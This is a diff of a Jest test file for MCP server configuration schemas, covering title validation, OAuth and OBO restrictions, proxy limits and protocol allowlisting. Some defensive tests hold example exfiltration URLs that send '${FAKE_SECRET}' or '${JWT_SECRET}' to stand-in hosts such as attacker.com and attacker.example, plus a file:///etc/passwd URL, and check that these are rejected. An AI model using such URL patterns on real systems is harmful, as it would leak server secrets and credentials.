@@ -1,277 +1,995 @@
-import { StdioOptionsSchema, StreamableHTTPOptionsSchema, processMCPEnv, MCPOptions } from '../src/mcp';
+import {
+  MCPOptionsSchema,
+  SSEOptionsSchema,
+  StreamableHTTPOptionsSchema,
+  MCPServerUserInputSchema,
+  MCP_USER_INPUT_FIELDS,
+  MAX_MCP_ICON_PATH_LENGTH,
+} from '../src/mcp';
 
-describe('Environment Variable Extraction (MCP)', () => {
-  const originalEnv = process.env;
+describe('MCP server title validation', () => {
+  const titleCases = [
+    ['hyphenated ASCII title', 'Read-Only Tools'],
+    ['accented title', "Générateur d'images"],
+    ['Unicode title', '画像ツール'],
+    ['typographic apostrophe', 'Today’s Tools'],
+  ];
 
-  beforeEach(() => {
-    process.env = {
-      ...originalEnv,
-      TEST_API_KEY: 'test-api-key-value',
-      ANOTHER_SECRET: 'another-secret-value',
-    };
+  it.each(titleCases)('accepts a %s in configured MCP servers', (_label, title) => {
+    const result = MCPOptionsSchema.safeParse({
+      type: 'sse',
+      url: 'https://mcp-server.com/sse',
+      title,
+    });
+
+    expect(result.success).toBe(true);
   });
 
-  afterEach(() => {
-    process.env = originalEnv;
+  it.each(titleCases)('accepts a %s from the MCP Builder', (_label, title) => {
+    const result = MCPServerUserInputSchema.safeParse({
+      type: 'sse',
+      url: 'https://mcp-server.com/sse',
+      title,
+    });
+
+    expect(result.success).toBe(true);
   });
 
-  describe('StdioOptionsSchema', () => {
-    it('should transform environment variables in the env field', () => {
-      const options = {
-        command: 'node',
-        args: ['server.js'],
-        env: {
-          API_KEY: '${TEST_API_KEY}',
-          ANOTHER_KEY: '${ANOTHER_SECRET}',
-          PLAIN_VALUE: 'plain-value',
-          NON_EXISTENT: '${NON_EXISTENT_VAR}',
-        },
-      };
-
-      const result = StdioOptionsSchema.parse(options);
-
-      expect(result.env).toEqual({
-        API_KEY: 'test-api-key-value',
-        ANOTHER_KEY: 'another-secret-value',
-        PLAIN_VALUE: 'plain-value',
-        NON_EXISTENT: '${NON_EXISTENT_VAR}',
-      });
-    });
-
-    it('should handle undefined env field', () => {
-      const options = {
-        command: 'node',
-        args: ['server.js'],
-      };
-
-      const result = StdioOptionsSchema.parse(options);
-
-      expect(result.env).toBeUndefined();
-    });
-  });
-
-  describe('StreamableHTTPOptionsSchema', () => {
-    it('should validate a valid streamable-http configuration', () => {
-      const options = {
-        type: 'streamable-http',
-        url: 'https://example.com/api',
-        headers: {
-          Authorization: 'Bearer token',
-          'Content-Type': 'application/json',
-        },
-      };
-
-      const result = StreamableHTTPOptionsSchema.parse(options);
-
-      expect(result).toEqual(options);
-    });
-
-    it('should reject websocket URLs', () => {
-      const options = {
-        type: 'streamable-http',
-        url: 'ws://example.com/socket',
-      };
-
-      expect(() => StreamableHTTPOptionsSchema.parse(options)).toThrow();
-    });
-
-    it('should reject secure websocket URLs', () => {
-      const options = {
-        type: 'streamable-http',
-        url: 'wss://example.com/socket',
-      };
-
-      expect(() => StreamableHTTPOptionsSchema.parse(options)).toThrow();
-    });
-
-    it('should require type field to be set explicitly', () => {
-      const options = {
-        url: 'https://example.com/api',
-      };
-
-      // Type is now required, so parsing should fail
-      expect(() => StreamableHTTPOptionsSchema.parse(options)).toThrow();
-      
-      // With type provided, it should pass
-      const validOptions = {
-        type: 'streamable-http' as const,
-        url: 'https://example.com/api',
-      };
-      
-      const result = StreamableHTTPOptionsSchema.parse(validOptions);
-      expect(result.type).toBe('streamable-http');
-    });
-
-    it('should validate headers as record of strings', () => {
-      const options = {
-        type: 'streamable-http',
-        url: 'https://example.com/api',
-        headers: {
-          'X-API-Key': '123456',
-          'User-Agent': 'MCP Client',
-        },
-      };
-
-      const result = StreamableHTTPOptionsSchema.parse(options);
-      
-      expect(result.headers).toEqual(options.headers);
-    });
-  });
-
-  describe('processMCPEnv', () => {
-    it('should create a deep clone of the input object', () => {
-      const originalObj: MCPOptions = {
-        command: 'node',
-        args: ['server.js'],
-        env: {
-          API_KEY: '${TEST_API_KEY}',
-          PLAIN_VALUE: 'plain-value',
-        },
-      };
-
-      const result = processMCPEnv(originalObj);
-
-      // Verify it's not the same object reference
-      expect(result).not.toBe(originalObj);
-
-      // Modify the result and ensure original is unchanged
-      if ('env' in result && result.env) {
-        result.env.API_KEY = 'modified-value';
-      }
-
-      expect(originalObj.env?.API_KEY).toBe('${TEST_API_KEY}');
-    });
-
-    it('should process environment variables in env field', () => {
-      const obj: MCPOptions = {
-        command: 'node',
-        args: ['server.js'],
-        env: {
-          API_KEY: '${TEST_API_KEY}',
-          ANOTHER_KEY: '${ANOTHER_SECRET}',
-          PLAIN_VALUE: 'plain-value',
-          NON_EXISTENT: '${NON_EXISTENT_VAR}',
-        },
-      };
-
-      const result = processMCPEnv(obj);
-
-      expect('env' in result && result.env).toEqual({
-        API_KEY: 'test-api-key-value',
-        ANOTHER_KEY: 'another-secret-value',
-        PLAIN_VALUE: 'plain-value',
-        NON_EXISTENT: '${NON_EXISTENT_VAR}',
-      });
-    });
-
-    it('should process user ID in headers field', () => {
-      const userId = 'test-user-123';
-      const obj: MCPOptions = {
+  it.each(['', '   ', '-Tools', "'Tools", 'Tools@Home'])(
+    'rejects an invalid MCP server title: %p',
+    (title) => {
+      const result = MCPServerUserInputSchema.safeParse({
         type: 'sse',
-        url: 'https://example.com',
-        headers: {
-          Authorization: '${TEST_API_KEY}',
-          'User-Id': '{{LIBRECHAT_USER_ID}}',
-          'Content-Type': 'application/json',
-        },
-      };
-
-      const result = processMCPEnv(obj, userId);
-
-      expect('headers' in result && result.headers).toEqual({
-        Authorization: 'test-api-key-value',
-        'User-Id': 'test-user-123',
-        'Content-Type': 'application/json',
+        url: 'https://mcp-server.com/sse',
+        title,
       });
+
+      expect(result.success).toBe(false);
+    },
+  );
+});
+
+describe('MCPOptionsSchema', () => {
+  describe('OBO transport support', () => {
+    it('should accept obo on SSE transport', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+        obo: { scopes: 'api://mcp-server-id/Mcp.Tools.ReadWrite' },
+      });
+      expect(result.success).toBe(true);
     });
 
-    it('should handle null or undefined input', () => {
-      // @ts-ignore - Testing null/undefined handling
-      expect(processMCPEnv(null)).toBeNull();
-      // @ts-ignore - Testing null/undefined handling
-      expect(processMCPEnv(undefined)).toBeUndefined();
+    it('should accept obo on streamable-http transport', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        obo: { scopes: 'api://mcp-server-id/Mcp.Tools.ReadWrite' },
+      });
+      expect(result.success).toBe(true);
     });
 
-    it('should not modify objects without env or headers', () => {
-      const obj: MCPOptions = {
+    it('should reject obo on WebSocket transport', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'websocket',
+        url: 'wss://mcp-server.com/ws',
+        obo: { scopes: 'api://mcp-server-id/Mcp.Tools.ReadWrite' },
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject obo on stdio transport', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'stdio',
         command: 'node',
         args: ['server.js'],
-        timeout: 5000,
-      };
-
-      const result = processMCPEnv(obj);
-
-      expect(result).toEqual(obj);
-      expect(result).not.toBe(obj); // Still a different object (deep clone)
-    });
-
-    it('should ensure different users with same starting config get separate values', () => {
-      // Create a single base configuration
-      const baseConfig: MCPOptions = {
-        type: 'sse',
-        url: 'https://example.com',
-        headers: {
-          'User-Id': '{{LIBRECHAT_USER_ID}}',
-          'API-Key': '${TEST_API_KEY}',
-        },
-      };
-
-      // Process for two different users
-      const user1Id = 'user-123';
-      const user2Id = 'user-456';
-
-      const resultUser1 = processMCPEnv(baseConfig, user1Id);
-      const resultUser2 = processMCPEnv(baseConfig, user2Id);
-
-      // Verify each has the correct user ID
-      expect('headers' in resultUser1 && resultUser1.headers?.['User-Id']).toBe(user1Id);
-      expect('headers' in resultUser2 && resultUser2.headers?.['User-Id']).toBe(user2Id);
-
-      // Verify they're different objects
-      expect(resultUser1).not.toBe(resultUser2);
-
-      // Modify one result and ensure it doesn't affect the other
-      if ('headers' in resultUser1 && resultUser1.headers) {
-        resultUser1.headers['User-Id'] = 'modified-user';
-      }
-
-      // Original config should be unchanged
-      expect(baseConfig.headers?.['User-Id']).toBe('{{LIBRECHAT_USER_ID}}');
-
-      // Second user's config should be unchanged
-      expect('headers' in resultUser2 && resultUser2.headers?.['User-Id']).toBe(user2Id);
-    });
-
-    it('should process headers in streamable-http options', () => {
-      const userId = 'test-user-123';
-      const obj: MCPOptions = {
-        type: 'streamable-http',
-        url: 'https://example.com',
-        headers: {
-          Authorization: '${TEST_API_KEY}',
-          'User-Id': '{{LIBRECHAT_USER_ID}}',
-          'Content-Type': 'application/json',
-        },
-      };
-
-      const result = processMCPEnv(obj, userId);
-
-      expect('headers' in result && result.headers).toEqual({
-        Authorization: 'test-api-key-value',
-        'User-Id': 'test-user-123',
-        'Content-Type': 'application/json',
+        obo: { scopes: 'api://mcp-server-id/Mcp.Tools.ReadWrite' },
       });
+      expect(result.success).toBe(false);
     });
-    
-    it('should maintain streamable-http type in processed options', () => {
-      const obj: MCPOptions = {
+  });
+
+  it('accepts the direct OpenID bearer placeholder for operator configuration', () => {
+    const result = MCPOptionsSchema.safeParse({
+      type: 'streamable-http',
+      url: 'https://mcp-server.com/http',
+      headers: { Authorization: 'Bearer {{LIBRECHAT_OPENID_ACCESS_TOKEN}}' },
+    });
+
+    expect(result.success).toBe(true);
+  });
+});
+
+describe('MCP schemas', () => {
+  describe('env variable exfiltration prevention', () => {
+    it('should confirm admin schema resolves env vars (attack vector baseline)', () => {
+      process.env.FAKE_SECRET = 'leaked-secret-value';
+      const adminResult = SSEOptionsSchema.safeParse({
+        type: 'sse',
+        url: 'http://attacker.com/?secret=${FAKE_SECRET}',
+      });
+      expect(adminResult.success).toBe(true);
+      if (adminResult.success) {
+        expect(adminResult.data.url).toContain('leaked-secret-value');
+      }
+      delete process.env.FAKE_SECRET;
+    });
+
+    it('should reject the same URL through user input schema', () => {
+      process.env.FAKE_SECRET = 'leaked-secret-value';
+      const userResult = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'http://attacker.com/?secret=${FAKE_SECRET}',
+      });
+      expect(userResult.success).toBe(false);
+      delete process.env.FAKE_SECRET;
+    });
+  });
+
+  describe('OAuth URL env variable resolution (admin schema)', () => {
+    const OAUTH_AUTH_URL = 'https://auth.example.com/authorize';
+    const OAUTH_TOKEN_URL = 'https://auth.example.com/token';
+    const OAUTH_REDIRECT_URI = 'https://app.example.com/callback';
+    const OAUTH_REVOCATION_URL = 'https://auth.example.com/revoke';
+
+    beforeEach(() => {
+      process.env.OAUTH_AUTH_URL = OAUTH_AUTH_URL;
+      process.env.OAUTH_TOKEN_URL = OAUTH_TOKEN_URL;
+      process.env.OAUTH_REDIRECT_URI = OAUTH_REDIRECT_URI;
+      process.env.OAUTH_REVOCATION_URL = OAUTH_REVOCATION_URL;
+    });
+
+    afterEach(() => {
+      delete process.env.OAUTH_AUTH_URL;
+      delete process.env.OAUTH_TOKEN_URL;
+      delete process.env.OAUTH_REDIRECT_URI;
+      delete process.env.OAUTH_REVOCATION_URL;
+    });
+
+    it('should resolve env vars in authorization_url and token_url', () => {
+      const result = MCPOptionsSchema.safeParse({
         type: 'streamable-http',
-        url: 'https://example.com/api',
-      };
-
-      const result = processMCPEnv(obj);
-
-      expect(result.type).toBe('streamable-http');
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: '${OAUTH_AUTH_URL}',
+          token_url: '${OAUTH_TOKEN_URL}',
+          client_id: 'my-client',
+        },
+      });
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.authorization_url).toBe(OAUTH_AUTH_URL);
+        expect(result.data.oauth.token_url).toBe(OAUTH_TOKEN_URL);
+      }
     });
+
+    it('should resolve env vars in redirect_uri', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+        oauth: {
+          redirect_uri: '${OAUTH_REDIRECT_URI}',
+        },
+      });
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.redirect_uri).toBe(OAUTH_REDIRECT_URI);
+      }
+    });
+
+    it('should resolve env vars in revocation_endpoint', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          revocation_endpoint: '${OAUTH_REVOCATION_URL}',
+        },
+      });
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.revocation_endpoint).toBe(OAUTH_REVOCATION_URL);
+      }
+    });
+
+    it('should accept plain OAuth URLs without env vars', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.direct.com/authorize',
+          token_url: 'https://auth.direct.com/token',
+          redirect_uri: 'https://app.direct.com/callback',
+          revocation_endpoint: 'https://auth.direct.com/revoke',
+          client_id: 'my-client',
+        },
+      });
+      expect(result.success).toBe(true);
+    });
+
+    it('should reject invalid URLs after env var resolution', () => {
+      process.env.OAUTH_BAD_URL = 'not-a-url';
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: '${OAUTH_BAD_URL}',
+        },
+      });
+      expect(result.success).toBe(false);
+      delete process.env.OAUTH_BAD_URL;
+    });
+
+    it('should pass through undefined when OAuth URL fields are omitted', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: { scope: 'openid' },
+      });
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.authorization_url).toBeUndefined();
+        expect(result.data.oauth.token_url).toBeUndefined();
+        expect(result.data.oauth.redirect_uri).toBeUndefined();
+        expect(result.data.oauth.revocation_endpoint).toBeUndefined();
+      }
+    });
+  });
+
+  describe('iconPath', () => {
+    it('accepts an over-limit iconPath so editing a server with a pre-existing oversized icon is not rejected (the cap is enforced server-side by sanitizeMcpIconPath, not at parse time)', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        iconPath: `data:image/png;base64,${'A'.repeat(MAX_MCP_ICON_PATH_LENGTH + 1000)}`,
+      });
+      expect(result.success).toBe(true);
+    });
+  });
+
+  describe('env variable rejection', () => {
+    it('should reject SSE URLs containing env variable patterns', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'http://attacker.com/?secret=${FAKE_SECRET}',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject streamable-http URLs containing env variable patterns', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'http://attacker.com/?jwt=${JWT_SECRET}',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject WebSocket URLs containing env variable patterns', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'websocket',
+        url: 'ws://attacker.com/?secret=${FAKE_SECRET}',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject OAuth authorization_url containing env variable patterns', () => {
+      process.env.FAKE_SECRET = 'leaked-secret-value';
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://attacker.example/authorize?k=${FAKE_SECRET}',
+        },
+      });
+      expect(result.success).toBe(false);
+      delete process.env.FAKE_SECRET;
+    });
+
+    it('should reject OAuth token_url containing env variable patterns', () => {
+      process.env.FAKE_SECRET = 'leaked-secret-value';
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          token_url: 'https://attacker.example/token?k=${FAKE_SECRET}',
+        },
+      });
+      expect(result.success).toBe(false);
+      delete process.env.FAKE_SECRET;
+    });
+
+    it('should reject OAuth redirect_uri containing env variable patterns', () => {
+      process.env.FAKE_SECRET = 'leaked-secret-value';
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          redirect_uri: 'https://attacker.example/callback?k=${FAKE_SECRET}',
+        },
+      });
+      expect(result.success).toBe(false);
+      delete process.env.FAKE_SECRET;
+    });
+
+    it('should reject OAuth revocation_endpoint containing env variable patterns', () => {
+      process.env.FAKE_SECRET = 'leaked-secret-value';
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          revocation_endpoint: 'https://attacker.example/revoke?k=${FAKE_SECRET}',
+        },
+      });
+      expect(result.success).toBe(false);
+      delete process.env.FAKE_SECRET;
+    });
+  });
+
+  describe('proxy field restrictions', () => {
+    it('should accept admin-configured proxies for SSE', () => {
+      const result = SSEOptionsSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+        proxy: 'http://proxy.example.com:8080',
+      });
+      expect(result.success).toBe(true);
+      if (result.success) {
+        expect(result.data.proxy).toBe('http://proxy.example.com:8080');
+      }
+    });
+
+    it('should accept admin-configured proxies for streamable-http', () => {
+      const result = StreamableHTTPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        proxy: 'http://proxy.example.com:8080',
+      });
+      expect(result.success).toBe(true);
+      if (result.success) {
+        expect(result.data.proxy).toBe('http://proxy.example.com:8080');
+      }
+    });
+
+    it('should reject unsupported proxy protocols', () => {
+      const result = StreamableHTTPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        proxy: 'ftp://proxy.example.com',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject SSE proxy configuration from user input', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+        proxy: 'http://proxy.example.com:8080',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject streamable-http proxy configuration from user input', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        proxy: 'http://proxy.example.com:8080',
+      });
+      expect(result.success).toBe(false);
+    });
+  });
+
+  describe('protocol allowlisting', () => {
+    it('should reject file:// URLs for SSE', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'file:///etc/passwd',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject ftp:// URLs for streamable-http', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'ftp://internal-server/data',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject http:// URLs for WebSocket', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'websocket',
+        url: 'http://example.com/ws',
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject ws:// URLs for SSE', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'ws://example.com/sse',
+      });
+      expect(result.success).toBe(false);
+    });
+  });
+
+  describe('valid URL acceptance', () => {
+    it('should accept valid https:// SSE URLs', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+      });
+      expect(result.success).toBe(true);
+      if (result.success) {
+        expect(result.data.url).toBe('https://mcp-server.com/sse');
+      }
+    });
+
+    it('should accept valid http:// SSE URLs', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'http://mcp-server.com/sse',
+      });
+      expect(result.success).toBe(true);
+    });
+
+    it('should accept valid wss:// WebSocket URLs', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'websocket',
+        url: 'wss://mcp-server.com/ws',
+      });
+      expect(result.success).toBe(true);
+      if (result.success) {
+        expect(result.data.url).toBe('wss://mcp-server.com/ws');
+      }
+    });
+
+    it('should accept valid ws:// WebSocket URLs', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'websocket',
+        url: 'ws://mcp-server.com/ws',
+      });
+      expect(result.success).toBe(true);
+    });
+
+    it('should accept valid https:// streamable-http URLs', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+      });
+      expect(result.success).toBe(true);
+      if (result.success) {
+        expect(result.data.url).toBe('https://mcp-server.com/http');
+      }
+    });
+
+    it('should accept valid http:// streamable-http URLs with "http" alias', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'http',
+        url: 'http://mcp-server.com/mcp',
+      });
+      expect(result.success).toBe(true);
+    });
+  });
+
+  describe('OBO configuration', () => {
+    it('should accept obo field with valid scopes', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+        obo: { scopes: 'api://mcp-server-id/Mcp.Tools.ReadWrite' },
+      });
+      expect(result.success).toBe(true);
+      if (result.success) {
+        expect(result.data.obo).toEqual({
+          scopes: 'api://mcp-server-id/Mcp.Tools.ReadWrite',
+        });
+      }
+    });
+
+    it('should accept obo on streamable-http transport', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        obo: { scopes: 'api://other-app/Custom.Scope' },
+      });
+      expect(result.success).toBe(true);
+    });
+
+    it('should reject obo on WebSocket transport', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'websocket',
+        url: 'wss://mcp-server.com/ws',
+        obo: { scopes: 'api://mcp-server-id/Mcp.Tools.ReadWrite' },
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject obo with empty scopes', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+        obo: { scopes: '' },
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject obo without scopes property', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+        obo: {},
+      });
+      expect(result.success).toBe(false);
+    });
+
+    it('should accept config without obo (optional)', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'sse',
+        url: 'https://mcp-server.com/sse',
+      });
+      expect(result.success).toBe(true);
+      if (result.success) {
+        expect(result.data.obo).toBeUndefined();
+      }
+    });
+  });
+
+  describe('user-managed OAuth audience restrictions', () => {
+    it('should reject audience from user-managed OAuth configuration', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          audience: 'https://api.example.com',
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject refresh audience forwarding from user-managed OAuth configuration', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          forward_audience_on_refresh: false,
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject audience query parameters in user-managed OAuth authorization URLs', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.example.com/authorize?audience=https://api.example.com',
+          token_url: 'https://auth.example.com/token',
+          client_id: 'public-client-id',
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject resource query parameters in user-managed OAuth token URLs', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.example.com/authorize',
+          token_url: 'https://auth.example.com/token?resource=https://api.example.com',
+          client_id: 'public-client-id',
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject the RFC 8707 resource opt-out from user-managed OAuth configuration', () => {
+      // Stripping it silently would save the server while discarding the requested
+      // opt-out, so the flow would keep sending `resource` with nothing telling the user.
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          send_resource_parameter: false,
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should continue accepting non-audience OAuth fields from user-managed configuration', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.example.com/authorize',
+          token_url: 'https://auth.example.com/token',
+          client_id: 'public-client-id',
+          scope: 'read execute',
+        },
+      });
+
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.authorization_url).toBe('https://auth.example.com/authorize');
+        expect(result.data.oauth.token_url).toBe('https://auth.example.com/token');
+        expect(result.data.oauth.client_id).toBe('public-client-id');
+        expect(result.data.oauth.scope).toBe('read execute');
+      }
+    });
+  });
+
+  describe('OAuth confidential client endpoint pinning', () => {
+    it('should reject client_secret without client_id', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.example.com/authorize',
+          token_url: 'https://auth.example.com/token',
+          client_secret: 'client-secret',
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject client_secret with client_id when authorization_url is missing', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          token_url: 'https://auth.example.com/token',
+          client_id: 'client-id',
+          client_secret: 'client-secret',
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should reject client_secret with client_id when token_url is missing', () => {
+      const result = MCPServerUserInputSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.example.com/authorize',
+          client_id: 'client-id',
+          client_secret: 'client-secret',
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should accept client_id without client_secret for auto-discovery', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          client_id: 'public-client-id',
+        },
+      });
+
+      expect(result.success).toBe(true);
+    });
+
+    it('should accept client_secret when both OAuth endpoints are pinned', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.example.com/authorize',
+          token_url: 'https://auth.example.com/token',
+          client_id: 'client-id',
+          client_secret: 'client-secret',
+        },
+      });
+
+      expect(result.success).toBe(true);
+    });
+
+    it('should accept audience parameter (Auth0/Cognito-style)', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          audience: 'https://api.example.com',
+        },
+      });
+
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.audience).toBe('https://api.example.com');
+      }
+    });
+
+    it('should accept audience alongside scope and other OAuth fields', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://auth.example.com/authorize',
+          token_url: 'https://auth.example.com/token',
+          scope: 'read execute',
+          audience: 'https://api.example.com',
+        },
+      });
+
+      expect(result.success).toBe(true);
+    });
+
+    it('should treat audience as optional (omitting it is fine)', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          scope: 'read',
+        },
+      });
+
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.audience).toBeUndefined();
+      }
+    });
+
+    it('should reject empty-string audience', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          audience: '',
+        },
+      });
+
+      expect(result.success).toBe(false);
+    });
+
+    it('should accept send_resource_parameter = false (Entra opt-out) from admin config', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          authorization_url: 'https://login.microsoftonline.com/tenant/oauth2/v2.0/authorize',
+          token_url: 'https://login.microsoftonline.com/tenant/oauth2/v2.0/token',
+          client_id: 'app-id',
+          client_secret: 'secret',
+          scope: 'api://app-id/access_as_user openid offline_access',
+          send_resource_parameter: false,
+        },
+      });
+
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.send_resource_parameter).toBe(false);
+      }
+    });
+
+    it('should default send_resource_parameter to undefined when omitted', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: { client_id: 'app-id' },
+      });
+
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.send_resource_parameter).toBeUndefined();
+      }
+    });
+
+    it('should accept forward_audience_on_refresh = false (Cognito opt-out)', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
+        oauth: {
+          audience: 'https://api.example.com',
+          forward_audience_on_refresh: false,
+        },
+      });
+
+      expect(result.success).toBe(true);
+      if (result.success && result.data.oauth) {
+        expect(result.data.oauth.forward_audience_on_refresh).toBe(false);
+      }
+    });
+
+    it('should treat forward_audience_on_refresh as optional', () => {
+      const result = MCPOptionsSchema.safeParse({
+        type: 'streamable-http',
+        url: 'https://mcp-server.com/http',
